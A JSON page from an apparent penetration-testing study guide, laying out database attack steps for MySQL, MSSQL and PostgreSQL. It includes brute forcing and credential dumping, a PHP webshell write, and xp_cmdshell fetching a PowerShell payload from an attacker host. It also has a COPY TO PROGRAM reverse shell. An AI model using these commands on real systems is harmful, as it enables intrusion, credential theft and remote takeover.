@@ -1,0 +1,592 @@
+{
+ "slug": "databases",
+ "title": "Databases — MySQL, MSSQL & PostgreSQL",
+ "navTitle": "",
+ "icon": "🗄️",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 80,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "databases"
+ ],
+ "description": "three database engines, one page, because the exam question is always the same: can I log in, what can this account read, and can it run a command? MySQL, MSSQL and PostgreSQL each have a different default, a different file-read primitive, and a different route from query to shell.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "databases-detect-databases",
+   "title": "Detect databases",
+   "rawTitle": "Detect databases",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "databases-01",
+     "n": "01",
+     "title": "Fingerprint the database ports",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -Pn -sV -p1433,3306,5432 <TARGET_IP>\nnmap -p1433 --script ms-sql-info,ms-sql-empty-password <TARGET_IP>\nnmap -p3306 --script mysql-info,mysql-empty-password <TARGET_IP>\nnmap -p5432 --script pgsql-brute --script-args userdb=<USERLIST>,passdb=<WORDLIST> <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the engine and version, default-instance names, and an empty-password result.",
+      "decision": "3306 → Step 02. 1433 → Step 06. 5432 → Step 10.",
+      "next": "the matching engine section.",
+      "mistake": "scanning only the default port. MSSQL named instances live on dynamic ports; use `-p-` after the first sweep.",
+      "evidence": "the version banner and any default-credential hit."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "postgres",
+     "tags": [
+      "postgres"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-mysql",
+   "title": "MySQL",
+   "rawTitle": "MySQL",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "databases-02",
+     "n": "02",
+     "title": "Try anonymous and default logins",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "mysql -u root -h <TARGET_IP>\nmysql -u root --password= -h <TARGET_IP>\nmysql -u root -p -h <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a prompt without a password, or `Access denied` that tells you the account exists.",
+      "decision": "login succeeds → Step 03. `Access denied` with `root@localhost` only → you need a local account or a config file.",
+      "next": "Step 03.",
+      "mistake": "omitting `-h`. Without it the client tries the local socket and the error has nothing to do with the target.",
+      "evidence": "the login result and the account/host pair it accepted."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mysql",
+     "tags": [
+      "mysql"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-03",
+     "n": "03",
+     "title": "Enumerate with the account you have",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "mysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> -e \"SHOW DATABASES;\"\nmysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> -e \"SELECT @@version, user();\"\nmysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> -e \"SELECT user, host, plugin, authentication_string FROM mysql.user;\""
+      },
+      {
+       "lang": "sql",
+       "code": "SHOW DATABASES;\nUSE <DATABASE>;\nSHOW TABLES;\nDESCRIBE users;\nSELECT * FROM users LIMIT 10;\nSHOW GRANTS;\nSELECT @@datadir, @@version_compile_os, @@hostname;"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "application schemas, password hashes in `mysql.user`, and `FILE` or `SUPER` in `SHOW GRANTS`.",
+      "decision": "`FILE` privilege → Step 04. Credentials in an application table → reuse them against SSH or the app.",
+      "next": "Step 04 or credential reuse.",
+      "mistake": "stopping at `SHOW DATABASES`. The value is in the application tables and the grants.",
+      "evidence": "the schema list, the user/hash rows, and the grant output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mysql",
+     "tags": [
+      "mysql"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-04",
+     "n": "04",
+     "title": "Read and write files as the database user",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "sql",
+       "code": "SHOW VARIABLES LIKE 'secure_file_priv';\nSELECT LOAD_FILE('/etc/passwd');\nSELECT LOAD_FILE('/var/www/html/config.php');\nSELECT '<?php system($_GET[\"c\"]); ?>' INTO OUTFILE '/var/www/html/cmd.php';"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`secure_file_priv` empty (any path), a readable `/etc/passwd`, or an application config with database credentials.",
+      "decision": "`LOAD_FILE` works → read configs and keys. `secure_file_priv` set to a directory → only that directory is readable or writable.",
+      "next": "Step 05.",
+      "mistake": "assuming `LOAD_FILE` needs `FILE` only. It also needs the server process to be able to read the path, and `secure_file_priv` must allow it.",
+      "evidence": "the variable value and the file content you recovered."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mysql",
+     "tags": [
+      "mysql"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-05",
+     "n": "05",
+     "title": "Dump, crack, and reuse",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "mysqldump -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> --all-databases --routines --triggers > dump.sql\nmysql -u <USERNAME> -p'<PASSWORD>' -h <TARGET_IP> < dump.sql\nhydra -l root -P <WORDLIST> <TARGET_IP> mysql\nhydra -L <USERLIST> -P <WORDLIST> <TARGET_IP> mysql\ngrep -Eria \"DB_|mysql|password\" /var/www/ 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a full dump, a password that also works on SSH, or connection strings in a webroot.",
+      "decision": "dump obtained → search it for hashes and credentials. A credential works elsewhere → move to that service.",
+      "next": "the Passwords or SSH page.",
+      "mistake": "cracking every hash before checking whether the plaintext is sitting in a config file.",
+      "evidence": "the dump filename, the credential source, and the service it opened."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mysql",
+     "tags": [
+      "mysql"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-mssql",
+   "title": "MSSQL",
+   "rawTitle": "MSSQL",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "databases-06",
+     "n": "06",
+     "title": "Fingerprint MSSQL and test the SA default",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -p1433 --script ms-sql-info,ms-sql-empty-password <TARGET_IP>\nimpacket-mssqlclient <DOMAIN>/<USERNAME>:'<PASSWORD>'@<TARGET_IP> -windows-auth\nsqsh -S <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' -h\nsqlcmd -S <TARGET_IP> -U <USERNAME> -P '<PASSWORD>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the instance name, version, and a successful login as `sa` or a domain account.",
+      "decision": "login works → Step 07. `Login failed` → try SQL authentication without `-windows-auth`, then local accounts.",
+      "next": "Step 07.",
+      "mistake": "using `-windows-auth` against an instance that only accepts SQL logins, or the reverse.",
+      "evidence": "the instance info and the accepted login."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mssql",
+     "tags": [
+      "mssql"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-07",
+     "n": "07",
+     "title": "Enumerate role, databases, and permissions",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "sql",
+       "code": "SELECT @@version;\nSELECT SYSTEM_USER;\nSELECT IS_SRVROLEMEMBER('sysadmin');\nSELECT name FROM master.dbo.sysdatabases;\nSELECT * FROM fn_my_permissions(NULL, 'SERVER');"
+      },
+      {
+       "lang": "sql",
+       "code": "USE <DATABASE>;\nSELECT table_name FROM INFORMATION_SCHEMA.TABLES;\nSELECT * FROM users;"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`1` from `IS_SRVROLEMEMBER`, application tables with credentials, and server-level permissions.",
+      "decision": "sysadmin → Step 08. Not sysadmin → Step 09 (impersonation and linked servers).",
+      "next": "Step 08 or Step 09.",
+      "mistake": "assuming a valid login is sysadmin. The role check decides which exploit path exists.",
+      "evidence": "the version, role result, database list, and any credential rows."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mssql",
+     "tags": [
+      "mssql"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-08",
+     "n": "08",
+     "title": "Enable xp_cmdshell",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "sql",
+       "code": "EXEC sp_configure 'show advanced options', 1; RECONFIGURE;\nEXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;\nEXEC xp_cmdshell 'whoami';\nEXEC xp_cmdshell 'powershell -c IEX(New-Object Net.WebClient).DownloadString(\"http://<ATTACKER_IP>/rev.ps1\")';"
+      },
+      {
+       "lang": "text",
+       "code": "# inside impacket-mssqlclient\nenable_xp_cmdshell\nxp_cmdshell whoami"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a command result under the SQL service account, usually `NT SERVICE\\MSSQLSERVER`.",
+      "decision": "command execution → capture proof and enumerate locally. `xp_cmdshell` blocked by policy → Step 09 or the OLE write path.",
+      "next": "local privilege escalation.",
+      "mistake": "enabling the procedure and expecting SYSTEM. The service account is privileged but not SYSTEM; escalate from there.",
+      "evidence": "the `whoami` output and the exact commands that enabled the feature."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mssql",
+     "tags": [
+      "mssql"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-09",
+     "n": "09",
+     "title": "Impersonate or pivot through a linked server",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "sql",
+       "code": "SELECT DISTINCT b.name FROM sys.server_permissions a\nJOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id\nWHERE a.permission_name = 'IMPERSONATE';\nEXECUTE AS LOGIN = 'sa';\nSELECT SYSTEM_USER;\nREVERT;"
+      },
+      {
+       "lang": "sql",
+       "code": "SELECT srvname, isremote FROM sysservers;\nSELECT name, is_linked FROM sys.servers;\nEXECUTE('select @@servername, system_user, is_srvrolemember(''sysadmin'')') AT [<TARGET_HOST>];\nEXECUTE('EXEC xp_cmdshell ''whoami''') AT [<TARGET_HOST>];"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "an account you may impersonate, or a linked server whose credentials are more privileged than yours.",
+      "decision": "impersonation works → rerun Step 08 as `sa`. A linked server answers → execute there and record the second host.",
+      "next": "Step 08 on the new context.",
+      "mistake": "forgetting `REVERT`. The context change persists for the session and confuses later queries.",
+      "evidence": "the impersonation grant, the linked-server list, and the remote `whoami`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mssql",
+     "tags": [
+      "mssql"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-10",
+     "n": "10",
+     "title": "Read files and write a webshell through OLE",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "sql",
+       "code": "SELECT * FROM OPENROWSET(BULK N'C:/Windows/System32/drivers/etc/hosts', SINGLE_CLOB) AS Contents;"
+      },
+      {
+       "lang": "sql",
+       "code": "EXEC sp_configure 'show advanced options', 1; RECONFIGURE;\nEXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;\nDECLARE @OLE INT, @FileID INT;\nEXECUTE sp_OACreate 'Scripting.FileSystemObject', @OLE OUT;\nEXECUTE sp_OAMethod @OLE, 'OpenTextFile', @FileID OUT, 'c:\\inetpub\\wwwroot\\proof.txt', 8, 1;\nEXECUTE sp_OAMethod @FileID, 'WriteLine', Null, 'write-test';\nEXECUTE sp_OADestroy @FileID;\nEXECUTE sp_OAMethod @OLE, 'CopyFile', Null, 'C:\\Windows\\Temp\\cmd.aspx', 'C:\\inetpub\\wwwroot\\cmd.aspx';\nEXECUTE sp_OADestroy @OLE;"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a successful file read, then a file write under the webroot.",
+      "decision": "write succeeds → request the webshell over HTTP. OLE disabled → use `xp_cmdshell` to copy a file instead.",
+      "next": "the HTTP page for the webshell.",
+      "mistake": "writing to a path the SQL service account cannot reach. Check the webroot and the service account first.",
+      "evidence": "the file-read output and the HTTP response from the planted file."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "mssql",
+     "tags": [
+      "mssql"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-postgresql",
+   "title": "PostgreSQL",
+   "rawTitle": "PostgreSQL",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "databases-11",
+     "n": "11",
+     "title": "Log in and enumerate",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "psql -h <TARGET_IP> -U postgres\npsql -h <TARGET_IP> -U postgres -d postgres\npsql \"postgresql://<USERNAME>:<PASSWORD>@<TARGET_IP>:5432/<DATABASE>\"\nPGPASSWORD='<PASSWORD>' psql -h <TARGET_IP> -U <USERNAME> -d <DATABASE>"
+      },
+      {
+       "lang": "text",
+       "code": "\\du\n\\l\n\\dt\n\\dn\n\\c <DATABASE>\n\\x\nSELECT current_user, session_user;\nSELECT usename, usesuper FROM pg_user;\nSELECT table_schema, table_name FROM information_schema.tables;"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a `postgres` superuser login, application tables with credentials, and the superuser flag.",
+      "decision": "superuser → Step 12. Normal account → dump the tables and reuse credentials.",
+      "next": "Step 12 or credential reuse.",
+      "mistake": "forgetting `-d`. Some servers reject a connection without a database name.",
+      "evidence": "the role list, database list, and any credential rows."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "postgres",
+     "tags": [
+      "postgres"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "databases-12",
+     "n": "12",
+     "title": "Superuser file access and command execution",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "sql",
+       "code": "SELECT pg_read_file('/etc/passwd');\nSELECT pg_read_file('/var/www/html/config.php');\nSELECT pg_ls_dir('/var/www/html');\nCOPY (SELECT 'probe') TO '/tmp/probe';\nCOPY (SELECT '') TO PROGRAM 'id > /tmp/pg_out';\nSELECT pg_read_file('/tmp/pg_out');\nCREATE TABLE cmd_exec(cmd_output text);\nCOPY cmd_exec FROM PROGRAM 'whoami';\nSELECT * FROM cmd_exec;\nCOPY (SELECT '') TO PROGRAM 'bash -c \"bash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\"';"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "file content returned, or `whoami` output in `cmd_exec`.",
+      "decision": "`COPY... TO PROGRAM` works → command execution as the `postgres` user. Only `pg_read_file` works → read configs and credentials.",
+      "next": "local privilege escalation from the database account.",
+      "mistake": "assuming `pg_read_file` is enough for a shell. It is not; `COPY... TO PROGRAM` is the execution primitive.",
+      "evidence": "the file content or command output and the SQL that produced it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "postgres",
+     "tags": [
+      "postgres"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Port",
+      "First test",
+      "Escalation"
+     ],
+     "rows": [
+      [
+       "3306",
+       "`mysql -u root -h` (Step 02)",
+       "`LOAD_FILE` / `OUTFILE` (Step 04)"
+      ],
+      [
+       "1433",
+       "`mssqlclient -windows-auth` (Step 06)",
+       "`xp_cmdshell`, impersonation, linked servers (Steps 08-09)"
+      ],
+      [
+       "5432",
+       "`psql -U postgres` (Step 11)",
+       "`COPY... TO PROGRAM` (Step 12)"
+      ],
+      [
+       "Any",
+       "Credentials in an app table",
+       "Reuse on SSH, SMB, or the web app"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "MySQL `Access denied` for `root@%`",
+       "Host-based grant",
+       "Try `root@localhost` from the target, or read the app config"
+      ],
+      [
+       "`LOAD_FILE` returns NULL",
+       "`secure_file_priv` or no `FILE` privilege",
+       "Check the variable and `SHOW GRANTS`"
+      ],
+      [
+       "MSSQL TLS or login error",
+       "Wrong auth mode or old encryption",
+       "Try without `-windows-auth`; add `-ssl` variants"
+      ],
+      [
+       "`xp_cmdshell` still disabled",
+       "Policy or missing sysadmin",
+       "Check the role; try impersonation"
+      ],
+      [
+       "`psql` asks for a password forever",
+       "Wrong auth method",
+       "Use the URI form or `PGPASSWORD`"
+      ],
+      [
+       "PostgreSQL `COPY` permission denied",
+       "Not superuser",
+       "Look for another role or credential"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "Engine and version for every open database port.",
+      "The login and role that worked, with `sysadmin` or superuser status.",
+      "The database and table that held credentials.",
+      "File-read output and the path it came from.",
+      "Command-execution output and the account it ran as."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man mysql`, `man psql`, `impacket-mssqlclient -h`.",
+      "HackTricks, SQL databases:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "databases-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes. `mysql`, `mysqldump`, `psql`, `sqsh`, and `impacket-mssqlclient` are installed on the audit host; `sqlcmd` is not, so that alternative is **Environment Dependent**. Nothing was run against a live database, so every step is **Documented**. The impersonation, linked-server, OLE-write, and PostgreSQL execution steps are marked **Advanced** and are configuration dependent."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 12,
+ "commandCount": 18
+}
